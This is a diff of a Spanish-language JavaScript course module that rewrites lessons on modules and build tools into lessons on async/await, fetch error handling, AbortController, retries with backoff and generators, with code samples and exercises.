@@ -1,8 +1,10 @@
-# Módulo 7: Módulos modernos y herramientas de build
+# Módulo 7: Asincronía II — async/await y fetch
+
+> **De dónde venimos:** En el [Módulo 6: Event Loop](/curso/javascript/6) cerraste *Diagrama y demo ejecutable que predice el orden exacto de ejecución de un script asíncrono*. Ahora abres `~/labs/javascript/m7` dentro del proyecto **Seguimiento público accesible** para dar el siguiente paso lógico: **Asincronía II — async/await y fetch**.
 
 ## Aprende construyendo
 
-### Tema 1: ESM frente a CommonJS · Intermedio · 40 min
+### Tema 1: async/await sobre promesas · Intermedio · 45 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -11,33 +13,36 @@
 
 Al finalizar este tema podrás:
 
-- Configurar un proyecto Node.js en modo ESM mediante `"type": "module"` en `package.json` y separar el dominio (`crearGuia`) de su punto de entrada.
-- Distinguir la resolución estática de `import`/`export` en ESM frente a la carga dinámica con `require` en CommonJS.
-- Diagnosticar errores típicos al ejecutar módulos ESM directamente en Node, como omitir la extensión `.js` o mezclar sintaxis CommonJS y ESM.
+- Escribir flujos asíncronos lineales con `async` / `await` sobre promesas existentes.
+- Distinguir operaciones secuenciales dependientes de operaciones independientes ejecutables en paralelo con `Promise.all`.
+- Demostrar empíricamente que `await` suspende únicamente la función `async` actual sin bloquear el hilo principal.
 
-> **Problema real:** Un servicio Node.js migrado parcialmente a `import`/`export` falla al arrancar con `ERR_MODULE_NOT_FOUND` porque las rutas relativas omiten `.js`, o lanza `ReferenceError: require is not defined in ES module scope` al mezclar archivos CommonJS sin extensión `.cjs`.
+> **Problema real:** Un cargador de perfil ejecuta `const usuario = await fetchUser(); const pedidos = await fetchOrders(); const alertas = await fetchAlerts();` en serie aunque ninguna petición dependa de la anterior, triplicando el tiempo de carga percibido por el usuario (*waterfall* innecesario).
 
-> **Modelo mental:** En ESM el motor V8 construye el grafo completo de módulos en tres fases antes de ejecutar código (construcción, instanciación de bindings vivos y evaluación); en CommonJS, `require()` se ejecuta de forma síncrona durante el tiempo de ejecución devolviendo una copia del objeto `module.exports`.
-
-#### Glosario del tema
-
-- **ESM (ECMAScript Modules):** Sistema estándar de módulos de JavaScript basado en `import`/`export` estáticos, analizable antes de la ejecución.
-- **CommonJS (CJS):** Formato histórico de Node.js basado en `require()` y `module.exports`, resuelto dinámicamente en tiempo de ejecución.
-- **Export nombrado:** Contrato explícito (`export function crearGuia`) que obliga al consumidor a importar el símbolo con su nombre exacto y facilita el análisis estático.
+> **Modelo mental:** Una función `async` siempre devuelve una `Promise`. Al encontrar `await promesa`, el motor suspende la ejecución de **esa función** y guarda su continuación; el hilo queda libre para atender eventos, renders u otras funciones, y cuando la promesa se resuelve, la continuación se agenda como *microtask* en el *Event Loop*.
 
 #### CÓMO FUNCIONA
 ```mermaid
-flowchart LR
-    ESM["ESM: import/export estático"] --> GRAPH["grafo analizable"] --> SHAKE["tree-shaking"]
-    CJS["CommonJS: require dinámico"] --> RUNTIME["resolución al ejecutar"]
+sequenceDiagram
+    participant UI as Interfaz de la app
+    participant F as función async
+    participant API as API
+    UI->>F: consultarGuia()
+    F->>API: await fetch(...)
+    Note over F: se pausa solo esta función
+    API-->>F: respuesta
+    F-->>UI: Promise con la guía
 ```
 
-1. **Grafo estático en ESM (`import`/`export`):** Al ser declarativos y evaluarse antes de ejecutar el código, las herramientas de build construyen el grafo completo de dependencias de forma estática y aplican *tree-shaking* eliminando exports no utilizados.
-2. **Resolución dinámica en CommonJS (`require`):** Como `require()` es una función síncrona que puede llamarse dentro de `if` o con rutas construidas en ejecución, el grafo solo se conoce al correr el programa y dificulta la poda automática.
-3. **Implicación práctica:** Usar ESM en proyectos nuevos estandariza el código entre Node.js y navegadores modernos y habilita optimizaciones de empaquetado más agresivas.
+1. **Invocación que siempre retorna una `Promise`:** Cuando la interfaz llama a `consultarGuia()` (marcada `async`), recibe de inmediato una `Promise` pendiente mientras el cuerpo empieza a correr hasta el primer `await`.
+2. **Pausa local sin bloquear el hilo:** Al llegar a `await fetch(...)`, solo se suspende esta función `async`; el hilo principal queda libre para atender clics y animaciones mientras la API procesa la solicitud.
+3. **Reanudación automática como microtarea:** Cuando la respuesta llega, el motor reanuda `consultarGuia()` con el valor desenvuelto y resuelve la `Promise` devuelta a la UI (y si lanzas varias peticiones independientes, conviene lanzarlas con `Promise.all` para evitar un *waterfall*).
 
-#### REGLA PRÁCTICA
-Para código nuevo, usa ESM (`import`/`export`): al ser estático, una herramienta de build puede analizar el grafo de dependencias antes de ejecutar nada y eliminar lo que no se usa (tree-shaking). Solo recurre a `require` dinámico de CommonJS cuando necesites decidir en tiempo de ejecución qué módulo cargar, algo que ESM no permite de forma estática.
+#### Glosario del tema
+
+- **`async`:** Modificador que convierte el retorno de una función en una `Promise` y habilita la palabra clave `await` en su cuerpo.
+- **`await`:** Operador que suspende la función `async` hasta que la promesa derecha se resuelve o rechaza, devolviendo el valor desenvuelto o lanzando el error.
+- **Waterfall asíncrono:** Cadena secuencial de `await` independientes que impide la concurrencia y suma innecesariamente sus latencias.
 
 </details>
 
@@ -46,61 +51,52 @@ Para código nuevo, usa ESM (`import`/`export`): al ser estático, una herramien
 
 #### Implementación paso a paso
 
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno `src/consultas.js` · Estado previo: arrancas limpio en `~/labs/javascript/m7` tras completar la preparación inicial del capítulo · Ejecución: `mkdir ejemplo-async-await`.
+
+
 ```bash
-mkdir ejemplo-esm-cjs
-cd ejemplo-esm-cjs
+mkdir ejemplo-async-await
+cd ejemplo-async-await
 npm init -y
 mkdir src
 ```
 
-```text
-academia-web/
-├── package.json
-└── src/
-    ├── dominio/
-    │   └── guia.js
-    └── main.js
-```
+```javascript
+const esperar = (ms, valor) => new Promise(resolve => setTimeout(() => resolve(valor), ms));
 
-```json
-{
-  "name": "academia-web",
-  "private": true,
-  "type": "module",
-  "scripts": { "start": "node src/main.js" }
+async function consultarSecuencial() {
+  const guia = await esperar(50, 'RF-101');
+  const ruta = await esperar(50, `ruta-${guia}`);
+  return ruta;
 }
-```
 
-```js
-// Export nombrado: el consumidor conoce el nombre del contrato.
-export const ESTADOS = Object.freeze({ CREADA: "CREADA" });
-
-export function crearGuia(numero) {
-  // El dominio construye un objeto válido; no imprime ni lee la terminal.
-  if (!numero?.trim()) throw new TypeError("numero es obligatorio");
-  return { numero, estado: ESTADOS.CREADA };
+async function consultarEnParalelo() {
+  return Promise.all([esperar(50, 'RF-101'), esperar(50, 'RF-102')]);
 }
+
+console.time('secuencial');
+console.log(await consultarSecuencial());
+console.timeEnd('secuencial');
+console.time('paralelo');
+console.log(await consultarEnParalelo());
+console.timeEnd('paralelo');
 ```
 
-```js
-// La ruta incluye la extensión porque este archivo se ejecuta directamente en Node.
-import { crearGuia } from "./dominio/guia.js";
-
-const guia = crearGuia("RF-101");
-console.log(guia);
+```bash
+node src/consultas.js
 ```
 
-> **Trampa común:** Importar `./dominio/guia` sin la extensión `.js` funciona en algunos bundlers pero falla en Node.js puro con `ERR_MODULE_NOT_FOUND`, porque el algoritmo de resolución ESM de Node exige rutas explícitas con extensión.
+> **Trampa común:** Usar `array.forEach(async item => await procesar(item))`: `forEach` no espera promesas, dispara todas las iteraciones a la vez y continúa inmediatamente a la línea siguiente antes de que terminen. Usa `for...of` para ejecución secuencial o `Promise.all(array.map(...))` para concurrencia.
 
 #### Ejercicio verificable 1
 
-Si en `src/main.js` cambias `import { crearGuia } from "./dominio/guia.js"` por `const { crearGuia } = require("./dominio/guia.js")` manteniendo `"type": "module"` en `package.json`, ¿qué error lanza Node.js al ejecutar `npm start` y por qué?
+En `src/consultas.js`, ¿aproximadamente cuánto tarda `consultarSecuencial()` frente a `consultarEnParalelo()` y por qué `consultarEnParalelo()` no necesita `await` antes de `return Promise.all(...)`?
 
-**Respuesta esperada:** Lanza `ReferenceError: require is not defined in ES module scope` porque `"type": "module"` le indica a Node que interprete todos los `.js` del paquete como ESM, donde `require` no existe como variable global del módulo.
+**Respuesta esperada:** `consultarSecuencial()` tarda ~100 ms (50 ms + 50 ms) mientras `consultarEnParalelo()` tarda ~50 ms porque ambas promesas corren concurrentemente; no requiere `await` antes del `return` porque la función `async` ya devuelve la promesa de `Promise.all` (aunque dentro de un `try/catch` sí haría falta `return await` para capturar rechazos localmente).
 
 </details>
 
-### Tema 2: Tree-shaking y code-splitting · Intermedio · 40 min
+### Tema 2: try/catch en flujos asíncronos · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -109,30 +105,19 @@ Si en `src/main.js` cambias `import { crearGuia } from "./dominio/guia.js"` por 
 
 Al finalizar este tema podrás:
 
-- Diferenciar la eliminación de código muerto (*tree-shaking*) de la división en fragmentos bajo demanda (*code-splitting*) con `import()`.
-- Generar un bundle de producción con Vite/Rollup y verificar en los artefactos reales que `reporteNuncaUsado` desapareció y `auditoria.js` quedó en un chunk separado.
-- Medir el impacto de ambas técnicas en el tamaño del chunk inicial de la aplicación.
+- Capturar rechazos asíncronos con `try/catch/finally` asegurando la limpieza del estado de carga en la UI.
+- Verificar explícitamente `response.ok` tras `fetch()`, ya que los códigos HTTP 4xx y 5xx no rechazan la promesa.
+- Preservar la causa original de un fallo usando `{ cause }` y validar instancias reales con `Error.isError`.
 
-> **Problema real:** Una aplicación web tarda varios segundos en volverse interactiva en conexiones móviles porque importa estáticamente módulos pesados de reportes y auditoría que el usuario solo abre en una pantalla secundaria, y además incluye utilidades nunca invocadas con efectos laterales ocultos que impiden al bundler descartarlas.
+> **Problema real:** Un componente React muestra un spinner infinito porque `fetch('/api/usuarios')` responde HTTP `500`, `try` no comprueba `r.ok`, `r.json()` falla al parsear HTML de error o el manejador oculta el spinner solo al final del camino feliz omitiendo el bloque `finally`.
 
-> **Modelo mental:** Rollup recorre el árbol sintáctico (AST) desde el punto de entrada siguiendo únicamente los `import` estáticos que realmente se referencian para podar exports puros no usados (*tree-shaking*); cuando encuentra un `import()` dinámico, corta el grafo en ese borde y emite un chunk independiente que el navegador descarga solo cuando se ejecuta esa línea.
+> **Modelo mental:** Dentro de una función `async`, `await promesaRechazada` transforma el rechazo asíncrono en una excepción lanzada en ese punto exacto de la función, permitiendo que `try/catch/finally` funcione igual que con código síncrono. `fetch` solo rechaza por fallos de red o cancelación, nunca por respuestas HTTP válidas como 404 o 500.
 
 #### Glosario del tema
 
-- **Tree-shaking:** Eliminación en tiempo de build de exports ESM no referenciados y libres de efectos laterales (*side effects*).
-- **Code-splitting:** Separación del bundle en múltiples chunks para que el navegador descargue únicamente el código necesario en la carga inicial.
-- **Efecto lateral (*side effect*):** Código que muta estado externo al evaluarse el módulo (como modificar `window` o registrar listeners globales), impidiendo que el bundler lo elimine de forma segura.
-
-#### CÓMO FUNCIONA
-```mermaid
-flowchart LR
-    SOURCE["módulos fuente"] --> SHAKE["eliminar exports no usados"] --> MAIN["chunk inicial"]
-    SOURCE --> SPLIT["import dinámico"] --> LAZY["chunk bajo demanda"]
-```
-
-1. **Poda de código muerto (*tree-shaking*):** El bundler analiza los `import`/`export` estáticos desde los módulos fuente y descarta las funciones puras no referenciadas antes de construir el `chunk inicial`.
-2. **División de carga (*code-splitting*):** Cada `import()` dinámico actúa como punto de corte explícito donde el bundler separa un `chunk bajo demanda` independiente del bundle principal.
-3. **Impacto en velocidad de arranque:** El navegador descarga únicamente el código mínimo para mostrar la pantalla inicial y pide los chunks secundarios solo cuando el usuario realmente abre esas vistas.
+- **`response.ok`:** Booleano de `Response` que es `true` únicamente para códigos de estado HTTP entre `200` y `299`.
+- **Bloque `finally`:** Sección garantizada de ejecución tras `try` o `catch`, ideal para restablecer indicadores de carga (`loading = false`).
+- **Encadenamiento de causa (`{ cause }`):** Opción estándar del constructor `Error(msg, { cause })` que conserva la excepción original sin perder contexto técnico.
 
 </details>
 
@@ -141,60 +126,54 @@ flowchart LR
 
 #### Implementación paso a paso
 
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno `src/index.js` · Estado previo: continúas sobre el trabajo verificado en el **Tema 1** dentro de `~/labs/javascript/m7` · Ejecución: `mkdir ejemplo-errores-async`.
+
+```javascript
+function normalizarRechazo(valor) {
+  if (!Error.isError(valor)) {
+    return new TypeError('Se recibió un valor que no es Error', { cause: valor });
+  }
+  return valor;
+}
+```
+
 ```bash
-mkdir ejemplo-code-splitting
-cd ejemplo-code-splitting
+mkdir ejemplo-errores-async
+cd ejemplo-errores-async
 npm init -y
 mkdir src
 ```
 
+```js
+async function obtenerUsuarios() {
+  try {
+    const r = await fetch(url);
+    if (!r.ok) throw new Error(`HTTP ${r.status}`); // fetch NO rechaza por 404/500 solo
+    return await r.json();
+  } catch (error) {
+    console.error("Fallo:", error.message);
+    return []; // valor por defecto controlado
+  } finally {
+    ocultarIndicadorDeCarga(); // se ejecuta siempre, éxito o error
+  }
+}
+```
+
 ```bash
-npm install --save-dev vite
-npm pkg set scripts.dev="vite" scripts.build="vite build"
+node src/errores-asincronos.js
 ```
 
-```js
-export function resumenDiario(entregas) {
-  // Este export sí se usa y debe permanecer en el chunk inicial.
-  return `Entregas del día: ${entregas.length}`;
-}
-
-export function reporteNuncaUsado() {
-  // Al no importarse y no tener efectos laterales, Rollup puede eliminarlo.
-  return "MARCADOR_ELIMINADO";
-}
-```
-
-```js
-export function abrirAuditoria() {
-  // Este texto permite localizar el módulo en el chunk diferido.
-  console.log("AUDITORIA_CARGADA");
-}
-```
-
-```js
-import { resumenDiario } from "./reportes.js";
-
-console.log(resumenDiario([{ numero: "RF-101" }]));
-
-document.querySelector("#auditoria").addEventListener("click", async () => {
-  // import() crea un límite de carga bajo demanda para el bundler.
-  const { abrirAuditoria } = await import("./auditoria.js");
-  abrirAuditoria();
-});
-```
-
-> **Trampa común:** Importar `auditoria.js` de forma estática en otro archivo del proyecto anula el *code-splitting*: Rollup detecta que el módulo ya es requerido al arranque y lo fusiona dentro del chunk inicial aunque mantengas el `import()` dinámico en el manejador del clic.
+> **Trampa común:** Escribir `return promesa` dentro de un bloque `try` sin `await`: la función retorna inmediatamente la promesa pendiente y sale del `try/catch`, por lo que un rechazo posterior nunca entrará en el `catch` ni esperará a `finally` correctamente. Usa `return await promesa` dentro de `try`.
 
 #### Ejercicio verificable 2
 
-Tras ejecutar `npm run build` con el código del tema, buscas en la carpeta `dist/assets/` las cadenas `MARCADOR_ELIMINADO` y `AUDITORIA_CARGADA`. ¿En qué archivo debería aparecer cada una?
+En `obtenerUsuarios()`, si el servidor devuelve un estado HTTP `404` con cuerpo vacío, ¿qué línea dispara el paso al bloque `catch` y qué valor acaba devolviendo la función?
 
-**Respuesta esperada:** `MARCADOR_ELIMINADO` no debe aparecer en ningún archivo porque `reporteNuncaUsado` no se importa y el *tree-shaking* lo elimina; `AUDITORIA_CARGADA` debe aparecer únicamente en un chunk separado del bundle principal, cargado al hacer clic en `#auditoria`.
+**Respuesta esperada:** La línea `if (!r.ok) throw new Error(\`HTTP ${r.status}\`);` lanza `Error: HTTP 404`, el `catch` registra el fallo y devuelve `[]`, y el `finally` ejecuta `ocultarIndicadorDeCarga()`.
 
 </details>
 
-### Tema 3: Vite y esbuild · Intermedio · 40 min
+### Tema 3: fetch API y AbortController · Intermedio · 35 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -203,30 +182,19 @@ Tras ejecutar `npm run build` con el código del tema, buscas en la carpeta `dis
 
 Al finalizar este tema podrás:
 
-- Crear una aplicación web con Vite desde cero y ejecutar tanto el servidor de desarrollo (`npm run dev`) como el artefacto de producción (`npm run build` + `npm run preview`).
-- Explicar por qué Vite usa ESM nativo y `esbuild` en desarrollo, pero delega el empaquetado de producción a Rollup.
-- Diagnosticar errores de resolución de módulos o assets al servir la aplicación en desarrollo frente a la vista previa de producción.
+- Cancelar peticiones `fetch` obsoletas en vuelo conectando un `AbortController` mediante `signal`.
+- Distinguir una cancelación intencional (`AbortError`) de un fallo real de red para no mostrar falsos mensajes de error al usuario.
+- Eliminar condiciones de carrera donde respuestas antiguas lentas sobrescriben búsquedas más recientes.
 
-> **Problema real:** Un equipo nota que el servidor de desarrollo tarda 40 segundos en arrancar tras añadir nuevas pantallas porque el bundler reconstruye todo el grafo en cada inicio, y al pasar a producción aparecen rutas rotas a estilos o scripts que sí funcionaban en local.
+> **Problema real:** Un usuario teclea rápido `"a"` y luego `"abc"` en un buscador: la respuesta de `"abc"` llega en 80 ms, pero la de `"a"` tarda 400 ms y al resolver al final sobrescribe la pantalla con resultados viejos de `"a"`.
 
-> **Modelo mental:** En desarrollo, Vite sirve cada módulo ESM bajo demanda al navegador y usa `esbuild` (escrito en Go) solo para pre-empaquetar dependencias de `node_modules` y transpilar archivos individuales al vuelo; en producción, Rollup analiza el grafo entero para generar chunks minificados con hash de contenido en `dist/`.
+> **Modelo mental:** `AbortController` actúa como un interruptor remoto desacoplado: entregas su propiedad de solo lectura `controller.signal` a `fetch` (o `addEventListener`). Al invocar `controller.abort()`, el navegador marca la señal como abortada, corta la petición de red subyacente y rechaza la promesa con un error cuyo `name === 'AbortError'`.
 
 #### Glosario del tema
 
-- **Vite:** Herramienta de frontend que combina un servidor de desarrollo basado en ESM nativo con un pipeline de build de producción sobre Rollup.
-- **esbuild:** Empaquetador y transpilador ultrarrápido escrito en Go que Vite emplea en desarrollo para pre-empaquetar dependencias y transformar sintaxis.
-- **Hash de contenido:** Sufijo derivado del contenido de un asset compilado (por ejemplo `index-4a9b2c.js`) que permite caché agresiva en CDN sin servir versiones obsoletas.
-
-#### CÓMO FUNCIONA
-```mermaid
-flowchart LR
-    DEV["npm run dev"] --> NATIVE["ESM nativo + transformaciones esbuild"]
-    BUILD["npm run build"] --> ROLLUP["Rollup"] --> DIST["dist: chunks, hash y minificación"]
-```
-
-1. **Desarrollo instantáneo (`npm run dev`):** Vite no empaqueta toda la app al arrancar; sirve los archivos como ESM nativo directamente al navegador bajo demanda y usa `esbuild` (en Go) para transpilar archivos individuales y pre-empaquetar `node_modules` en milisegundos.
-2. **Empaquetado optimizado para producción (`npm run build`):** Al compilar para producción, Vite delega en `Rollup` para analizar todo el grafo, aplicar *tree-shaking*, dividir chunks, minificar y añadir *hashes* de caché en `dist/`.
-3. **Por qué conviene probar siempre el build:** Como `dev` y `build` usan mecanismos distintos, verificar con `vite preview` detecta rutas rotas o imports inválidos antes de desplegar.
+- **`AbortController`:** Objeto controlador con un método `.abort()` que permite cancelar una o más operaciones asíncronas vinculadas a su `signal`.
+- **`AbortSignal`:** Token de solo lectura pasado en `{ signal }` a `fetch` u otras APIs para escuchar notificaciones de cancelación.
+- **Condición de carrera (race condition):** Bug en el que el orden no determinista de llegada de operaciones concurrentes produce un estado final incorrecto.
 
 </details>
 
@@ -235,62 +203,40 @@ flowchart LR
 
 #### Implementación paso a paso
 
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno terminal en `~/labs/javascript/m7` · Estado previo: continúas sobre el trabajo verificado en el **Tema 2** dentro de `~/labs/javascript/m7` · Ejecución: `mkdir ejemplo-fetch-abort`.
+
 ```bash
-mkdir ejemplo-vite
-cd ejemplo-vite
+mkdir ejemplo-fetch-abort
+cd ejemplo-fetch-abort
 npm init -y
-npm install -D vite
 mkdir src
 ```
 
-```bash
-npm create vite@latest academia-web -- --template vanilla
-cd academia-web
-npm install
-```
-
 ```js
-import "./style.css";
-
-const entregas = [
-  { numero: "RF-101", estado: "CREADA" },
-  { numero: "RF-102", estado: "EN_RUTA" },
-];
-
-// map transforma datos del dominio en elementos visuales independientes.
-const elementos = entregas
-  .map(({ numero, estado }) => `<li><strong>${numero}</strong> — ${estado}</li>`)
-  .join("");
-
-document.querySelector("#app").innerHTML = `
-  <main>
-    <h1>Academia</h1>
-    <p>Entregas activas</p>
-    <ul>${elementos}</ul>
-  </main>
-`;
+const controlador = new AbortController();
+fetch(url, { signal: controlador.signal })
+  .catch(error => {
+    if (error.name === "AbortError") console.log("petición cancelada");
+  });
+// en una interacción posterior del usuario (nueva búsqueda):
+controlador.abort(); // cancela la petición anterior en curso
 ```
 
 ```bash
-npm run dev
+node src/busqueda-cancelable.js
 ```
 
-```bash
-npm run build
-npm run preview
-```
-
-> **Trampa común:** Dar por válida la aplicación solo porque funciona con `npm run dev` sin probar `npm run build` y `npm run preview`; los errores de rutas públicas, imports dinámicos no analizables o variables de entorno solo suelen aflorar en el bundle generado por Rollup.
+> **Trampa común:** Reutilizar el mismo `AbortController` ya abortado para la siguiente búsqueda: una vez que `signal.aborted` es `true`, cualquier nuevo `fetch(..., { signal })` se rechaza al instante. Crea un `new AbortController()` nuevo por cada solicitud.
 
 #### Ejercicio verificable 3
 
-¿Por qué `npm run dev` arranca casi al instante incluso cuando el proyecto crece en número de módulos, mientras que `npm run build` tarda proporcionalmente al tamaño total del código?
+Si el usuario dispara una segunda búsqueda que llama a `controlador.abort()` mientras la primera petición sigue esperando al servidor, ¿qué imprime el bloque `.catch` y cómo evitas mostrar una alerta roja de error al usuario?
 
-**Respuesta esperada:** Porque en desarrollo Vite no empaqueta toda la aplicación antes de arrancar: sirve los archivos ESM al navegador solo cuando una ruta los solicita; en `npm run build`, Rollup debe recorrer, optimizar, minificar y dividir todo el grafo para producir `dist/`.
+**Respuesta esperada:** El `.catch` recibe un error con `error.name === 'AbortError'` e imprime `'petición cancelada'`; para no mostrar alerta en UI, retornas temprano cuando `error.name === 'AbortError'` antes de actualizar el estado de error.
 
 </details>
 
-### Tema 4: package.json — exports, type y scripts · Intermedio · 40 min
+### Tema 4: Reintentos y timeouts manuales · Avanzado · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -299,31 +245,19 @@ npm run preview
 
 Al finalizar este tema podrás:
 
-- Configurar `"type"`, `"scripts"` y `"exports"` en `package.json` con un contrato claro entre el paquete y sus consumidores.
-- Encapsular rutas internas de una librería mediante el mapa `"exports"` para exponer únicamente los puntos de entrada públicos.
-- Ejecutar verificaciones reproducibles con `npm run check` y diagnosticar errores de JSON inválido o subrutas no exportadas.
+- Implementar una política acotada de reintentos con espera progresiva (*backoff*) solo para operaciones seguras o idempotentes.
+- Limitar el tiempo máximo de espera de una promesa usando `Promise.race` (o `AbortSignal.timeout`).
+- Evitar tormentas de reintentos (*thundering herd*) cuando un backend está saturado aplicando *jitter* aleatorio.
 
-> **Problema real:** Un consumidor importa directamente un archivo interno (`@academia/dominio/src/interno.js`) que el equipo de mantenimiento refactoriza semanas después, rompiendo la compilación de varios proyectos porque el paquete nunca restringió su API pública en `package.json`.
+> **Problema real:** Una app reintenta automáticamente un `POST /pagos` sin idempotencia cuando la respuesta tarda más de 2 segundos, o reintenta sin espera cada 0 ms un servicio caído, generando cargos duplicados o tumbando por completo el servidor al recuperarse.
 
-> **Modelo mental:** `package.json` actúa como manifiesto de resolución para Node.js y los bundlers: `"type"` fija el modo de parseo de los `.js`, `"exports"` crea una frontera estricta que bloquea cualquier subruta no declarada con `ERR_PACKAGE_PATH_NOT_EXPORTED`, y `"scripts"` estandariza los comandos que ejecutan desarrolladores y CI.
+> **Modelo mental:** La resiliencia combina tres salvaguardas: **timeout** (no esperar indefinidamente), **límite de intentos + backoff** (espaciar reintentos crecientemente con variación aleatoria/*jitter*), e **idempotencia** (reintentar solo lecturas `GET` o mutaciones con clave de idempotencia, nunca fallos definitivos de cliente como `400` o `404`).
 
 #### Glosario del tema
 
-- **Mapa `exports`:** Campo de `package.json` que define explícitamente qué subrutas puede importar un consumidor externo y oculta los archivos internos del paquete.
-- **`"type": "module"`:** Declaración del manifiesto que hace que Node.js interprete todos los archivos `.js` del alcance del paquete como ESM.
-- **Contrato de scripts:** Conjunto de comandos declarados en `"scripts"` (`dev`, `build`, `preview`, `check`) que garantizan la misma forma de construir y validar el proyecto en cualquier máquina.
-
-#### CÓMO FUNCIONA
-```mermaid
-flowchart LR
-    TYPE["type: formato de módulos"] --> NODE["interpretación de .js"]
-    EXPORTS["exports: API pública"] --> CONSUMER["consumidores permitidos"]
-    SCRIPTS["scripts: tareas repetibles"] --> TEAM["equipo y CI"]
-```
-
-1. **Formato de módulos con `"type"`:** Declarar `"type": "module"` indica a Node.js que interprete todos los archivos `.js` del paquete como ES Modules en vez de CommonJS.
-2. **Frontera pública estricta con `"exports"`:** El campo `exports` define los únicos puntos de entrada permitidos; cualquier consumidor que intente importar un archivo interno no listado recibe `ERR_PACKAGE_PATH_NOT_EXPORTED`, protegiendo tus refactors internos.
-3. **Automatización reproducible con `"scripts"`:** Centralizar `dev`, `build` y `test` en `scripts` garantiza que todo el equipo y los runners de CI ejecuten exactamente los mismos comandos.
+- **Backoff exponencial:** Estrategia que incrementa el tiempo de espera entre intentos fallidos consecutivos para aliviar la carga del servidor.
+- **Jitter:** Variación aleatoria añadida al tiempo de backoff para evitar que miles de clientes reintenten exactamente en el mismo milisegundo.
+- **Idempotencia:** Propiedad de una operación que produce el mismo efecto si se ejecuta una vez o varias veces (ej. `GET`, `PUT` o `POST` con clave única).
 
 </details>
 
@@ -331,54 +265,49 @@ flowchart LR
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno terminal en `~/labs/javascript/m7` · Estado previo: continúas sobre el trabajo verificado en el **Tema 3** dentro de `~/labs/javascript/m7` · Ejecución: `mkdir ejemplo-reintentos`.
+
 ```bash
-mkdir ejemplo-package-exports
-cd ejemplo-package-exports
+mkdir ejemplo-reintentos
+cd ejemplo-reintentos
 npm init -y
 mkdir src
 ```
 
-```json
-{
-  "name": "academia-web",
-  "private": true,
-  "type": "module",
-  "scripts": {
-    "dev": "vite",
-    "build": "vite build",
-    "preview": "vite preview",
-    "check": "npm run build"
-  },
-  "devDependencies": { "vite": "^7.0.0" }
-}
-```
-
-```json
-{
-  "name": "@academia/dominio",
-  "type": "module",
-  "exports": {
-    ".": "./src/index.js",
-    "./estados": "./src/estados.js"
+```js
+async function fetchConReintentos(url, intentos = 3) {
+  for (let i = 0; i < intentos; i++) {
+    try {
+      const r = await fetch(url);
+      if (r.ok) return await r.json();
+    } catch { /* reintenta */ }
+    await new Promise(res => setTimeout(res, 300 * (i + 1))); // backoff
   }
+  throw new Error("Falló tras varios intentos");
+}
+
+function conTimeout(promesa, ms) {
+  const timeout = new Promise((_, rej) => setTimeout(() => rej(new Error("timeout")), ms));
+  return Promise.race([promesa, timeout]);
 }
 ```
 
 ```bash
-npm run check
+node src/resiliencia.js
 ```
 
-> **Trampa común:** Añadir `"exports"` a una librería y olvidar incluir el punto de entrada raíz `"."` o declarar una coma final inválida en `package.json`; en el primer caso `import "@academia/dominio"` fallará con `ERR_PACKAGE_PATH_NOT_EXPORTED` y en el segundo `npm` abortará al parsear el JSON.
+> **Trampa común:** Reintentar errores HTTP `400`, `401` o `404` igual que errores `503` o de red: una petición mal formada nunca tendrá éxito al reintentarse y solo desperdicia cuota y latencia; lanza de inmediato ante errores 4xx no recuperables.
 
 #### Ejercicio verificable 4
 
-Dado el `package.json` de `@academia/dominio` del ejemplo (con `"exports"` definiendo solo `"."` y `"./estados"`), ¿qué sucede si otro paquete intenta ejecutar `import { crearGuia } from "@academia/dominio/src/guia.js"`?
+En `fetchConReintentos(url, 3)`, ¿cuánto espera el bucle después del primer fallo y después del segundo fallo, y qué pasa si `conTimeout(promesa, 500)` vence antes de que `promesa` responda?
 
-**Respuesta esperada:** Node.js y el bundler rechazan la importación con el error `ERR_PACKAGE_PATH_NOT_EXPORTED`, porque el campo `"exports"` bloquea el acceso a cualquier archivo interno que no esté listado explícitamente en el mapa.
+**Respuesta esperada:** Espera `300 ms` tras el primer fallo (`i = 0`) y `600 ms` tras el segundo (`i = 1`); en `conTimeout`, la promesa del timer rechaza primero con `Error('timeout')` y `Promise.race` rechaza inmediatamente a los 500 ms.
 
 </details>
 
-### Tema 5: import() dinámico e import.meta · Avanzado · 40 min
+### Tema 5: Generadores — function*, yield y yield* · Avanzado · 45 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -387,19 +316,19 @@ Dado el `package.json` de `@academia/dominio` del ejemplo (con `"exports"` defin
 
 Al finalizar este tema podrás:
 
-- Cargar módulos bajo demanda con `import()` dinámico y gestionar estados de carga, bloqueo de clics repetidos y recuperación ante fallos de red.
-- Resolver rutas a recursos relativos al módulo actual usando `new URL("./datos/catalogo.json", import.meta.url)` sin depender del directorio de trabajo ni de la ruta HTML.
-- Integrar una funcionalidad opcional (`abrirAuditoria`) que no penaliza el arranque de la aplicación.
+- Crear secuencias bajo demanda (*lazy evaluation*) con funciones generadoras `function*` y `yield`.
+- Controlar manualmente el avance de un generador mediante `.next()` o consumirlo con `for...of`.
+- Delegar subsecuencias completas limpiamente mediante `yield*`.
 
-> **Problema real:** Un módulo intenta cargar `./datos/catalogo.json` usando una ruta relativa como cadena simple (`fetch("./datos/catalogo.json")`), lo que funciona en `/` pero devuelve 404 cuando el usuario navega a una subruta como `/entregas/RF-101`, y un error de red al hacer `import()` deja el botón deshabilitado de forma permanente.
+> **Problema real:** Un módulo de exportación carga en memoria un array gigante con 500 000 registros transformados de golpe antes de procesar el primer lote, disparando el consumo de RAM cuando el usuario o el consumidor solo necesitaba las primeras páginas.
 
